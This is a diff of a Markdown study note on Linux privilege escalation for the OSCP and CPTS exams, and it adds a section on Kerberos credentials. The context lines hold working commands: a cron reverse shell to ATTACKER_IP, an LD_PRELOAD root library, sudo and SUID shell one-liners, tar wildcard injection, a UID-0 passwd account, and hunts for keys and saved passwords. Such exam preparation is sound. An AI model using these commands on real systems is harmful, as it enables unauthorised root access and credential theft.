@@ -1,12 +1,12 @@
 # 06a — Privilege Escalation (Linux)
 
-Related: [[searchsploit]]
+Related: [[searchsploit]] · [[0.7 cred_harvesting]] · [[0.8 lateral_movement]]
 
 Privilege escalation ("privesc") means going from the low-privilege user your first shell runs as (e.g. `www-data`) to **root**, the all-powerful account (UID 0). The method never changes: **enumerate first, exploit second**. Run the Quick First Pass, note every hit, then open the matching §3 section.
 
 > **Contents**  
 > **Start:** [[#1. Quick First Pass — run this block on every box|§1 Quick First Pass]] · [[#Offline triage script — SUID + sudo + capabilities in one paste|Offline triage]] · [[#2. Automated Tools|§2 Tools]]  
-> **Vectors:** [[#3.1 Dangerous Groups|3.1 Groups]] · [[#3.2 Sudo|3.2 Sudo]] · [[#3.3 SUID Binaries|3.3 SUID]] · [[#3.4 Capabilities|3.4 Capabilities]] · [[#3.5 Scheduled Jobs — cron, systemd timers, pspy|3.5 Cron/timers]] · [[#3.6 Writable passwd or readable shadow|3.6 passwd/shadow]] · [[#3.7 Credentials & SSH Keys|3.7 Creds & keys]] · [[#3.8 NFS no_root_squash|3.8 NFS]] · [[#3.9 Kernel / Public Exploits — LAST RESORT|3.9 Kernel/CVE]]  
+> **Vectors:** [[#3.1 Dangerous Groups|3.1 Groups]] · [[#3.2 Sudo|3.2 Sudo]] · [[#3.3 SUID Binaries|3.3 SUID]] · [[#3.4 Capabilities|3.4 Capabilities]] · [[#3.5 Scheduled Jobs — cron, systemd timers, pspy|3.5 Cron/timers]] · [[#3.6 Writable passwd or readable shadow|3.6 passwd/shadow]] · [[#3.7 Credentials & SSH Keys|3.7 Creds & keys]] ([[#Kerberos credentials on Linux|Kerberos]]) · [[#3.8 NFS no_root_squash|3.8 NFS]] · [[#3.9 Kernel / Public Exploits — LAST RESORT|3.9 Kernel/CVE]]  
 > **Other:** [[#4. Situational Awareness — know the box|§4 Situational awareness]] · [[#5. Reference|§5 Reference]] · [[#6. Exam Tips (CPTS / OSCP)|§6 Exam Tips]]
 
 > **How to use this note**
@@ -26,13 +26,13 @@ Privilege escalation ("privesc") means going from the low-privilege user your fi
 > 
 > - HackTricks — [Linux privesc checklist](https://book.hacktricks.wiki/en/linux-hardening/linux-privilege-escalation-checklist.html)
 > - InternalAllTheThings — [Linux privesc](https://swisskyrepo.github.io/InternalAllTheThings/redteam/escalation/linux-privilege-escalation/) (moved here from PayloadsAllTheThings — old links now point to a "moved" stub)
-> - GTFOBins — [gtfobins.github.io](https://gtfobins.github.io/) 
+> - GTFOBins — [gtfobins.github.io](https://gtfobins.github.io/)
 
 ---
 
 ## 1. Quick First Pass — run this block on every box
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # §3.1 groups: docker/lxd/disk/adm = often instant root
 id
@@ -66,14 +66,17 @@ cat ~/.bash_history 2>/dev/null
 cat /home/*/.bash_history 2>/dev/null
 # §3.7 readable private keys (id_rsa) → ssh as that user
 ls -la /home/*/.ssh /root/.ssh 2>/dev/null
-# §3.7 credentials in environment variables
-env | grep -iE "pass|key|secret|token"
+# §3.7 credentials in environment variables (KRB5CCNAME can point to a Kerberos cache)
+env | grep -iE "pass|key|secret|token|KRB5CCNAME"
 # §3.7 passwords in configs (DB creds → reuse with su)
 grep -rniE "pass(word)?\s*[=:]" /var/www /opt /etc 2>/dev/null | head -50
 # §3.7 configs / non-standard scripts
 ls -la /opt /home /var/www 2>/dev/null
 # §3.7 local mail: lab boxes leave hints and passwords here
 ls /var/mail /var/spool/mail 2>/dev/null
+
+# §3.7 joined to a Windows domain? output = yes → Kerberos credentials
+realm list 2>/dev/null
 
 # §3.8 NFS shares (no_root_squash?)
 cat /etc/exports 2>/dev/null
@@ -91,7 +94,7 @@ Then start **linpeas** (§2) and work your hits **in §3 order** while it runs �
 
 No tools to transfer, no internet: paste this into the target shell. It sorts your §3.2–3.4 results into **known GTFOBins hits**, **non-standard binaries to check by hand**, and **dangerous capabilities**. It's enumeration only (fine on OSCP and CPTS) — the same idea linpeas uses, as a fallback when you can't get linpeas onto the box.
 
-```bash
+```
 # ── TARGET MACHINE — paste as one block ───────────────────────
 # GTFOBins SUID list — refresh from gtfobins.github.io (filter: SUID) before the exam
 gtfo="aa_exec ab agetty alpine ar aria2c arj arp as ascii-xfr ash aspell atobm awk base32 base64 basenc basez bash bc bridge busybox bzip2 capsh cat chmod chown chroot cmp column comm cp cpio cpulimit csh csplit csvtool cupsfilter curl cut dash date dd debugfs dialog diff dig dmsetup docker dosbox ed efax emacs env eqn espeak expand expect file find fish flock fmt fold gawk gcore gdb genie genisoimage gimp grep gtester gzip hd head hexdump highlight hping3 iconv install ionice ip ispell jjs join jq jrunscript julia ksh ksshell kubectl ld.so less logsave look lua make mawk minicom more mosquitto msgattrib msgcat msgconv msgfilter msgmerge msguniq multitime mv nasm nawk ncftp nft nice nl nm nmap node nohup ntpdate od openssl openvpn pandoc paste perf perl pexec pg php pic pico pidstat pr ptx python python2 python3 rc readelf restic rev rlwrap rsync rtorrent run-parts rview rvim sash scanmem sed setarch setfacl setlock shuf soelim softlimit sort sqlite3 ss ssh-agent ssh-keygen ssh-keyscan sshpass start-stop-daemon stdbuf strace strings sysctl systemctl tac tail taskset tbl tclsh tee terraform tftp tic time timeout troff ul unexpand uniq unshare unsquashfs unzip update-alternatives uudecode uuencode vagrant varnishncsa view vigr vim vimdiff vipw w3m watch wc wget whiptail xargs xdotool xmodmap xmore xxd xz yash zsh zsoelim"
@@ -147,7 +150,7 @@ Automated tools give broad coverage fast, but they're **not exhaustive** and mis
 |**lse.sh** (Linux Smart Enumeration)|Adjustable verbosity (`-l0/1/2`)|`bash`|
 |**pspy**|Live process monitor — catches scheduled/hidden jobs|nothing (no root needed)|
 
-```bash
+```
 # ── ATTACKER MACHINE — serve the tools ────────────────────────
 python3 -m http.server 8000
 
@@ -176,7 +179,7 @@ Groups give extra rights to their members. A few groups are effectively root-equ
 
 `id` showing one of these is frequently the whole box.
 
-```bash
+```
 # ── TARGET MACHINE — docker group: mount the host's / into a container ──
 docker images                                    # need an image; any will do
 docker run -v /:/mnt --rm -it alpine chroot /mnt sh    # you're now root on the HOST filesystem
@@ -203,7 +206,7 @@ grep -riE "pass|pwd|secret" /var/log 2>/dev/null | head -50
 
 `sudo -l` is the highest-value check on the box after `id`. Three separate things can turn into root (or lateral movement): **what you're allowed to run**, **who you're allowed to run it as**, and **the sudo binary's own version**. Check all three.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 sudo -l              # what can I run, and AS WHOM?
 sudo -V | head -1    # sudo VERSION → Baron Samedit / -u#-1 / sudoedit CVEs below
@@ -213,7 +216,7 @@ sudo -V | head -1    # sudo VERSION → Baron Samedit / -u#-1 / sudoedit CVEs be
 
 #### Quick triage (offline)
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 sudo -n -l 2>/dev/null                                                          # -n = never prompt (no hang)
 sudo -n -l 2>/dev/null | grep -E 'NOPASSWD|SETENV|LD_PRELOAD|LD_LIBRARY_PATH|\(ALL'   # the risky bits
@@ -245,7 +248,7 @@ The run-as spec in parentheses matters as much as the command. **Sudo abuse is n
 
 Recognised tool? Look it up on GTFOBins under the **sudo** filter ([gtfobins.github.io](https://gtfobins.github.io/)) and run the one-liner.
 
-```bash
+```
 # ── TARGET MACHINE — common one-liners ────────────────────────
 sudo vim -c ':!/bin/bash'
 sudo find . -exec /bin/bash \; -quit
@@ -269,7 +272,7 @@ sudo -u user2 /bin/bash          # run as another user, not root
 
 A win even when it isn't a textbook GTFOBins entry.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 #   (root) NOPASSWD: /opt/scripts/backup.sh
 ls -la /opt/scripts/backup.sh                    # writable by you or your group?
@@ -281,13 +284,13 @@ sudo /opt/scripts/backup.sh                      # → root
 #   file-write → sudo <tool> ... → add a UID-0 line to /etc/passwd  (see §3.6)
 ```
 
-> **[FIELD NOTE] `secure_path` ≠ SUID behaviour.** When a command runs via `sudo`, sudoers' `secure_path` **resets `$PATH`** to a safe default. So the PATH-hijack trick from the SUID triage (Case A) does **not** work against a sudo-run script that calls bare command names — your `/tmp` isn't searched. The sudo-script vector relies on the script being **writable**, or on `env_keep`/`SETENV`, not on PATH.
+> **[FIELD NOTE] `secure_path` ≠ SUID behaviour.** When a command runs via `sudo`, sudoers' `secure_path` **resets $PATH** to a safe default. So the PATH-hijack trick from the SUID triage (Case A) does **not** work against a sudo-run script that calls bare command names — your `/tmp` isn't searched. The sudo-script vector relies on the script being **writable**, or on `env_keep`/`SETENV`, not on PATH.
 
 #### Case 3 — `env_keep` → LD_PRELOAD / LD_LIBRARY_PATH
 
 If `sudo -l` shows `env_keep+=LD_PRELOAD` (or `LD_LIBRARY_PATH`), sudo keeps your variable, so **any** allowed binary loads your library as root before it runs.
 
-```c
+```
 // ── ATTACKER or TARGET — pe.c (constructor form: robust on modern glibc) ──
 #include <stdlib.h>
 #include <unistd.h>
@@ -298,7 +301,7 @@ __attribute__((constructor)) void pwn() {
 }
 ```
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 gcc -fPIC -shared -nostartfiles -o /tmp/pe.so pe.c
 sudo LD_PRELOAD=/tmp/pe.so <any-binary-from-sudo-l>     # e.g. sudo LD_PRELOAD=/tmp/pe.so find
@@ -321,7 +324,7 @@ Check `sudo -V`. These are sudo-proper CVEs and belong here, not under kernel ex
 
 You need: `sudo -l` shows a line with `!root`, e.g. `(ALL, !root) /bin/bash`, and sudo < 1.8.28. The rule means "you may run bash as any user _except_ root". Asking for user ID `-1` slips past the check, and sudo turns `-1` into `0`, which is root.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # 1. Confirm the rule (look for !root in the run-as part)
 sudo -l
@@ -335,7 +338,7 @@ id
 
 You need: only a shell as any user. No sudo rights and no password needed, so this is the one to try when `sudo -l` gives nothing or asks for a password you don't have.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # 1. Check the version (1.8.2–1.8.31p2 or 1.9.0–1.9.5p1 = maybe vulnerable)
 sudo -V | head -1
@@ -347,13 +350,13 @@ sudoedit -s /
 cat /etc/os-release
 ```
 
-```bash
+```
 # ── ATTACKER MACHINE ──────────────────────────────────────────
 # 4. Get the PoC and send it to the target (see [[file_transfers]])
 git clone https://github.com/blasty/CVE-2021-3156
 ```
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # 5. Compile on the target (needs gcc/make there)
 cd CVE-2021-3156 && make
@@ -385,7 +388,7 @@ sudo -l / sudo -V
 
 A binary with the SUID bit runs with the **file owner's** privileges (usually root), no matter who launches it. It shows as `-rwsr-xr-x` — the `s` sits where the owner's `x` would be.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 find / -type f -perm -4000 -ls 2>/dev/null
 ```
@@ -394,7 +397,7 @@ find / -type f -perm -4000 -ls 2>/dev/null
 
 Sorts every SUID binary into GTFOBins hits, standard (ignored) and **non-standard** — the non-standard ones are what Steps 1–3 below are about. (All three checks in one paste → §1 _Offline triage script_.)
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 gtfo="aa_exec ab agetty alpine ar aria2c arj arp as ascii-xfr ash aspell atobm awk base32 base64 basenc basez bash bc bridge busybox bzip2 capsh cat chmod chown chroot cmp column comm cp cpio cpulimit csh csplit csvtool cupsfilter curl cut dash date dd debugfs dialog diff dig dmsetup docker dosbox ed efax emacs env eqn espeak expand expect file find fish flock fmt fold gawk gcore gdb genie genisoimage gimp grep gtester gzip hd head hexdump highlight hping3 iconv install ionice ip ispell jjs join jq jrunscript julia ksh ksshell kubectl ld.so less logsave look lua make mawk minicom more mosquitto msgattrib msgcat msgconv msgfilter msgmerge msguniq multitime mv nasm nawk ncftp nft nice nl nm nmap node nohup ntpdate od openssl openvpn pandoc paste perf perl pexec pg php pic pico pidstat pr ptx python python2 python3 rc readelf restic rev rlwrap rsync rtorrent run-parts rview rvim sash scanmem sed setarch setfacl setlock shuf soelim softlimit sort sqlite3 ss ssh-agent ssh-keygen ssh-keyscan sshpass start-stop-daemon stdbuf strace strings sysctl systemctl tac tail taskset tbl tclsh tee terraform tftp tic time timeout troff ul unexpand uniq unshare unsquashfs unzip update-alternatives uudecode uuencode vagrant varnishncsa view vigr vim vimdiff vipw w3m watch wc wget whiptail xargs xdotool xmodmap xmore xxd xz yash zsh zsoelim"   # refresh from gtfobins.github.io before the exam
 default="passwd sudo su mount umount chsh chfn newgrp gpasswd fusermount fusermount3 ssh-keysign polkit-agent-helper-1 dbus-daemon-launch-helper pkexec ping ping6 Xorg.wrap snap-confine ntfs-3g"
@@ -423,7 +426,7 @@ Recognised program (vim, find, nmap, cp, python, env…)? Search it on GTFOBins 
 
 A custom SUID binary almost always shells out to another program via `system()` or `exec*()`. `strings` prints the readable text inside the binary — including imported function names and the **command string** it runs. _How_ that command is written decides your exploit.
 
-```bash
+```
 strings /home/user/welcome | grep -iE 'system|exec|setuid|/bin|/usr|sh'
 ```
 
@@ -434,7 +437,7 @@ Read two things from the output:
 
 |What `strings` shows|How it's invoked|Your exploit|
 |---|---|---|
-|A **bare name**, no slash — e.g. `greetings`|resolved through **`$PATH`**|**Case A — PATH hijack**|
+|A **bare name**, no slash — e.g. `greetings`|resolved through **$PATH**|**Case A — PATH hijack**|
 |A bare name that **also exists as a writable file next to the binary**|runs that local file|**Case B — overwrite the callee**|
 |A **full absolute path** — e.g. `/opt/app/run.sh`|runs exactly that file|**Case C — only if you can write it** (`ls -la` it)|
 |No command at all, but it's a **file tool** (nano, cp, tee, dd…)|reads/writes files as root|**Case D — read shadow / write passwd**|
@@ -443,7 +446,7 @@ Read two things from the output:
 
 **Case A — bare name → PATH hijack.**
 
-```bash
+```
 cd /tmp
 echo '/bin/bash -p' > greetings          # name = the exact string from `strings`
 chmod +x greetings
@@ -454,20 +457,20 @@ id                                        # uid=0(root)
 
 **Case B — writable callee next to it → overwrite it.**
 
-```bash
+```
 cd /home/user
 printf '#!/bin/bash\n/bin/bash -p\n' > greetings && chmod +x greetings
 ./welcome
 id
 ```
 
-> **Why one method can work where the other seems to fail:** if the binary runs a **local** `greetings` (Case B), editing `$PATH` doesn't matter. If there's no local copy, PATH hijack is the move. When unsure, **overwriting the local callee is the more reliable of the two.**
+> **Why one method can work where the other seems to fail:** if the binary runs a **local** `greetings` (Case B), editing $PATH doesn't matter. If there's no local copy, PATH hijack is the move. When unsure, **overwriting the local callee is the more reliable of the two.**
 
 **Case C — absolute path you can write.** Overwrite that file with the same `printf` wrapper as Case B.
 
 **Case D — file tool → read or write as root instead of popping a shell.**
 
-```bash
+```
 # READ a hash to crack offline
 ./nano /etc/shadow                        # copy root's hash out
 
@@ -484,9 +487,9 @@ id
 
 #### PATH hijacking — the idea behind Case A
 
-`$PATH` is the list of folders the shell searches, in order, when a command is given **without** a full path (`greetings` instead of `/usr/bin/greetings`). If a root-run program calls a bare name, putting **your** folder first in `$PATH` makes it run **your** file. This works for SUID binaries; it usually does **not** work for sudo-run scripts (sudo resets `$PATH` — see §3.2 `secure_path`).
+$PATH is the list of folders the shell searches, in order, when a command is given **without** a full path (`greetings` instead of `/usr/bin/greetings`). If a root-run program calls a bare name, putting **your** folder first in $PATH makes it run **your** file. This works for SUID binaries; it usually does **not** work for sudo-run scripts (sudo resets $PATH — see §3.2 `secure_path`).
 
-```bash
+```
 strings /path/suid | grep -v "^/" | grep -v lib   # look for bare names like 'backup'
 ```
 
@@ -517,7 +520,7 @@ find / -perm -4000          → any NON-standard binary?
 
 Capabilities grant specific root powers without full root. They're **invisible to the SUID search** — `getcap` is a separate check.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 getcap -r / 2>/dev/null           # e.g. /usr/bin/python3 = cap_setuid+ep
 python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
@@ -526,7 +529,7 @@ python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 
 Only the dangerous ones (a box usually has just a handful of capabilities):
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 getcap -r / 2>/dev/null | grep -E 'cap_(setuid|setgid|dac_override|dac_read_search|sys_admin|sys_ptrace|chown|fowner)'
 ```
@@ -548,7 +551,7 @@ getcap -r / 2>/dev/null | grep -E 'cap_(setuid|setgid|dac_override|dac_read_sear
 
 #### Check — find the jobs
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 cat /etc/crontab
 ls -la /etc/cron.d/ /etc/cron.hourly/ /etc/cron.daily/ /etc/cron.weekly/
@@ -571,7 +574,7 @@ Snapshot tools miss short-lived jobs that start and exit between polls. pspy wat
 
 **Run it when:** crontab is empty but something is clearly scheduled, the scheduler is a systemd timer, or linpeas hints at cron without naming the job.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 chmod +x /tmp/pspy64 && /tmp/pspy64     # watch 2–5 min; UID=0 = root
 # CMD: UID=0 PID=1937 | /bin/bash /opt/monitoring/health_report.sh   ← real path + interval
@@ -593,7 +596,7 @@ If you can write to any of these, you can tell cron to run anything as root:
 |`/etc/cron.d/<file>`|same format as `/etc/crontab`|
 |`/var/spool/cron/crontabs/root`|`* * * * * <command>` (no USER field — runs as root)|
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 ls -la /etc/crontab /etc/cron.d /var/spool/cron/crontabs/ 2>/dev/null   # anything writable?
 echo '* * * * * root bash -c "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"' >> /etc/crontab
@@ -604,7 +607,7 @@ echo '* * * * * root bash -c "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"' >> /et
 
 ##### B — Hijack an existing job — writable script
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 ls -la /path/script.sh                           # writable? (incl. GROUP write)
 echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> /path/script.sh
@@ -614,7 +617,7 @@ echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> /path/script.sh
 
 ##### C — Hijack an existing job — missing script / no full path
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 grep "^PATH" /etc/crontab                        # cron's own PATH — any dir you can write?
 cat > /home/user/antivirus.sh << 'EOF'
@@ -628,7 +631,7 @@ chmod +x /home/user/antivirus.sh                 # start `nc -lvnp 4444` first
 
 A root job running `tar czf backup.tgz *` in a dir you can write: filenames starting with `--` become tar **options**.
 
-```bash
+```
 # ── TARGET MACHINE — inside the directory tar runs in ─────────
 echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > shell.sh
 touch -- "--checkpoint=1"
@@ -638,7 +641,7 @@ touch -- "--checkpoint-action=exec=sh shell.sh"
 
 > **[FIELD NOTE] Canary first — confirm you're editing the file root RUNS:**
 > 
-> ```bash
+> ```
 > echo 'touch /tmp/canary_$(date +%s)' >> /path/script.sh
 > # no /tmp/canary_* after one interval? → wrong copy → use pspy to find the real path
 > ```
@@ -650,7 +653,7 @@ The modern replacement for cron — and a vector old checklists miss. Two cases 
 - **Timer that RE-EXECUTES a script each run** → edit the script; it fires on the next tick. **Easy — prefer this.**
 - **Long-running `Type=simple` daemon (`while true`)** → the process holds the OLD code in memory and won't re-read your edit. Restarting it as non-root hits a polkit password prompt, and you can't `kill` a root PID. Usually **not** exploitable unless `Restart=always` and you can make it exit.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 systemctl list-timers --all
 systemctl cat <unit>.service      # ExecStart= is the exact path root runs
@@ -675,7 +678,7 @@ echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> script.sh   # �
 
 The exploit: add a second account with **UID 0** and a password you choose.
 
-```bash
+```
 # ── ATTACKER or TARGET ────────────────────────────────────────
 openssl passwd -1 -salt X pass123        # → $1$X$...
 
@@ -686,7 +689,7 @@ su hacker                                 # password: pass123 → id → uid=0
 
 **Quicker variant:** delete root's `x` so root has **no password** (`root::0:0:…`). Back the file up first; it changes the real root account (note it for cleanup):
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 cp /etc/passwd /tmp/passwd.bak
 # remove the x in root's line → empty password field
@@ -714,7 +717,7 @@ user        hash ($id$salt$hash)  last change · min · max · warn · inactive 
 
 **Old passwords: `/etc/security/opasswd`.** PAM keeps users' previous passwords here to stop reuse. Root-only by default, but check: a readable copy gives old hashes (often weak **MD5 `$1$`**), and old passwords show the user's **pattern** (`Summer2023!` → try `Winter2026!`).
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 ls -la /etc/security/opasswd
 # user:UID:count:hash1,hash2,…
@@ -725,11 +728,11 @@ cat /etc/security/opasswd
 
 ### 3.7 Credentials & SSH Keys
 
-**Check:** history files, configs, linpeas' password sections, `~/.ssh/` · **Vulnerable if:** you find a password or a readable private key.
+**Check:** history files, configs, linpeas' password sections, `~/.ssh/` · **Vulnerable if:** you find a password or a readable private key. Domain-joined? → [[#Kerberos credentials on Linux|Kerberos credentials on Linux]].
 
 Not an exploit — just reading what's lying around. Config files (`config.php`, `.env`, `wp-config.php`), logs and history files are the usual places; linpeas has dedicated sections that search them for you.
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 grep -a -iA3 "password" /tmp/lp.txt          # linpeas already searched configs/logs for you
 # e.g. /var/www/html/config.php: $conn = new mysqli(localhost, 'db_user', 'password123');
@@ -742,7 +745,7 @@ sudo -l                                      # …and as a sudo password
 - **Password reuse is the norm** — a DB password is frequently also a system user's (or root's) password. Try it everywhere, including SSH from your box.
 - **Readable private key** (`/home/*/.ssh/id_rsa`, `/root/.ssh/id_rsa`) → copy it to your box, `chmod 600`, `ssh -i`. Full workflow → [[ssh]]. **Hunt keys and protected files** (keys have no fixed name, so search the content):
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # private keys under ANY name (id_ed25519, backup.key, SSH.private…)
 grep -rlE '^-{5}BEGIN [A-Z0-9 ]*PRIVATE KEY-{5}$' /home /root /opt /var /etc /tmp 2>/dev/null
@@ -761,7 +764,7 @@ Copy hits to your box. Encrypted key or protected file → [[john]] (`ssh2john` 
 
 **1. Config files** (`.conf` · `.config` · `.cnf`) — list them, then only show the ones that mention a password:
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # config files outside the noisy system folders
 find / \( -name "*.conf" -o -name "*.config" -o -name "*.cnf" \) 2>/dev/null | grep -vE '^/(proc|sys|usr/share|usr/lib|snap)|/lib/|fonts|doc' > /tmp/confs.txt
@@ -772,7 +775,7 @@ xargs -a /tmp/confs.txt grep -HiE '^[^#;]*(user|pass|pwd)' 2>/dev/null
 
 **2. Databases** (SQLite files, SQL dumps):
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 find / \( -name "*.db" -o -name "*.sqlite*" -o -name "*.sql" \) 2>/dev/null | grep -vE '^/(proc|sys|usr|snap)|/lib/|cache/dictionaries'
 # open one: tables, then dump the users table
@@ -782,14 +785,14 @@ sqlite3 <file.db> "select * from users;"
 
 **3. Notes** (`.txt` or **no extension at all**):
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 find /home /root /opt /var/www -type f \( -name "*.txt" -o ! -name "*.*" \) 2>/dev/null | grep -v '/\.'
 ```
 
 **4. Scripts** (passwords hard-coded so they run unattended):
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 find /home /opt /var /srv /usr/local /etc/cron* \( -name "*.sh" -o -name "*.py" -o -name "*.pl" -o -name "*.go" -o -name "*.jar" -o -name "*.c" \) 2>/dev/null | grep -vE '/lib/|site-packages|dist-packages'
 # then grep them
@@ -800,7 +803,7 @@ grep -rliE 'pass|pwd|secret|token' /opt /home /usr/local/bin /etc/cron* 2>/dev/n
 
 **6. History and shell startup files** (all users, if readable):
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # last lines of every user's bash files (history, .bashrc, .bash_profile)
 tail -n 20 /home/*/.bash* /root/.bash* 2>/dev/null
@@ -819,7 +822,7 @@ cat /home/*/.zsh_history /home/*/.mysql_history /home/*/.python_history 2>/dev/n
 |`/var/log/mysql*` · `/var/log/mail.log`|Service logs (DB / mail auth)|
 |`/var/log/cron`|Cron runs (script paths)|
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # sudo commands, logins, user/password changes across all logs (gz included)
 zgrep -iE 'COMMAND=|session opened|accepted|password changed|new user|failed password' /var/log/* 2>/dev/null | tail -50
@@ -829,7 +832,7 @@ grep -riE 'pass(word)?=|pwd=' /var/log 2>/dev/null | head -50
 
 **8. Browser saved passwords (Firefox)** — encrypted per user, but decryptable offline:
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 # a profile with logins.json = saved logins
 ls -la /home/*/.mozilla/firefox/*/logins.json 2>/dev/null
@@ -837,7 +840,7 @@ ls -la /home/*/.mozilla/firefox/*/logins.json 2>/dev/null
 tar czf /tmp/ffprofile.tgz -C /home/<user>/.mozilla/firefox <profile>.default-release
 ```
 
-```bash
+```
 # ── ATTACKER MACHINE ──────────────────────────────────────────
 # firefox_decrypt (github.com/unode/firefox_decrypt) reads logins.json + key4.db
 tar xzf ffprofile.tgz
@@ -851,7 +854,7 @@ python3 firefox_decrypt.py ./<profile>.default-release
 
 **8b. Packet captures** — plaintext logins (FTP, HTTP, SNMP…) inside `.pcap` files:
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 find / \( -name "*.pcap" -o -name "*.pcapng" -o -name "*.cap" \) 2>/dev/null
 ```
@@ -868,7 +871,24 @@ find / \( -name "*.pcap" -o -name "*.pcapng" -o -name "*.cap" \) 2>/dev/null
 > - Run it:
 > - Reading the output:
 
-Every hit → creds table → try it with `su`, SSH, `sudo -l` and on other hosts (§3.7 above).
+Every hit → creds table. For recovered passwords, try `su`, SSH, `sudo -l` and other hosts (§3.7 above). Don't treat a Kerberos ticket or keytab as a plaintext password.
+
+#### Kerberos credentials on Linux
+
+> **When:** you find a domain identity in your user/group output, a Kerberos cache in the environment, or a service script referencing a keytab. A Linux machine does not need to be domain-joined to use Kerberos.
+
+|Clue|What it means|Next step|
+|---|---|---|
+|`realm list` shows `configured: kerberos-member`, or SSSD / winbind is running.|Possible AD integration; check the realm and allowed logins|[[0.7 cred_harvesting#Step 1 — Confirm Kerberos and AD integration\|Confirm integration]]|
+|`/etc/krb5.keytab`, `.keytab`, `.kt`, or `kinit -k -t` in a script|Long-term keys for a user, service or machine identity|[[0.7 cred_harvesting#Step 2 — Find keytabs and credential caches\|Find credential files]]|
+|`KRB5CCNAME` or a `krb5cc_…` file|Kerberos credentials with a limited lifetime|[[0.7 cred_harvesting#Step 5 — Inspect and select a file-based cache\|Check the cache]]|
+|Domain user or group with local sudo rights|A possible local escalation path if you can authenticate as that identity|Re-run [[#3.2 Sudo\|§3.2 Sudo]] under that identity|
+|Already root?|Protected credential files may now be accessible; this is credential harvesting, not local privesc|Revisit them → [[0.7 cred_harvesting#7. Linux Kerberos — Pass-the-Ticket from Linux\|§7 Linux Kerberos]]|
+
+- **Try as the current user first:** check readable credential files before escalating. A service identity may have a different set of local permissions.
+- **Local escalation:** a usable keytab or cache is not root by itself. Check whether the identity can log in locally and whether its actual sudo rules grant higher privileges. AD group membership alone does not guarantee Linux sudo rights.
+
+> **Report it:** if a readable credential file or service identity leads to local escalation, record the file permissions, the identity's actual local sudo rights and the resulting privilege level. Redact the credential material.
 
 ---
 
@@ -878,7 +898,7 @@ Every hit → creds table → try it with `su`, SSH, `sudo -l` and on other host
 
 An NFS export with `no_root_squash` treats root on **your** machine as root on the share. Create a SUID-root binary in the share from your box, then run it on the target.
 
-```bash
+```
 # ── TARGET MACHINE — check the exports ────────────────────────
 cat /etc/exports                  # e.g. /tmp *(rw,no_root_squash)
 
@@ -906,7 +926,7 @@ gcc /tmp/nfs/x.c -o /tmp/nfs/x -static && chmod +s /tmp/nfs/x
 
 Misconfiguration privesc abuses software set up poorly. Public exploits abuse a **bug in the software itself** (a CVE with published PoC).
 
-```bash
+```
 # ── ATTACKER MACHINE ──────────────────────────────────────────
 searchsploit linux kernel <ver>
 searchsploit -m <path>            # copy it locally, then READ it
@@ -931,7 +951,7 @@ Not vectors themselves, but they tell you who's here, what runs, and where to lo
 
 ### Users & groups
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 id                              # ← MOST IMPORTANT — groups map straight to attack paths
 id <otheruser>
@@ -949,9 +969,11 @@ find / -name id_rsa -o -name authorized_keys 2>/dev/null
 
 > **App-admin ≠ system-root.** A database row or web login with `role=admin` means nothing at the OS level. Keep the two buckets separate. **`sudo -l` asking for a password you don't have = that path is closed.** Don't guess.
 
+Domain identities can appear in Linux user and group lookups even when they are not listed in `/etc/passwd`. If you find domain users or AD services, follow [[#Kerberos credentials on Linux]].
+
 ### Operating system & processes
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 hostname                        # role hint (db01, web-prod…)
 uname -a; cat /proc/version     # kernel → searchsploit (last resort)
@@ -962,7 +984,7 @@ ps aux; ps axjf                 # root processes running scripts (axjf = tree vi
 
 ### Network
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
 ip a; ip route                  # extra interfaces = pivot; docker0 = containers present
 ss -tulpn                       # listening ports (netstat -tulpn on older boxes)
@@ -974,7 +996,7 @@ ip neigh                        # recently contacted hosts = pivot candidates
 
 ### Writable files & secrets
 
-```bash
+```
 # ── TARGET MACHINE ────────────────────────────────────────────
